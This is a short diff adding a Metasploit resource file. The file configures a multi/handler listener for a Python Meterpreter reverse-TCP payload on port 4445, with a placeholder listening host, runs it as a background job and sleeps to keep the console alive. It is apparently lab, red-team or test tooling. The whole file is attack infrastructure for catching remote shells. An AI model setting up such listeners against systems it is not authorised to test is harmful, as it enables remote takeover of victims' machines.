@@ -1,0 +1,9 @@
+use exploit/multi/handler
+set ExitOnSession false
+set LHOST __LHOST__
+set PAYLOAD python/meterpreter/reverse_tcp
+set LPORT 4445
+run -j -z
+jobs
+# keep the console (and the handler job) alive: without a TTY msfconsole exits when the resource file ends
+sleep 1500
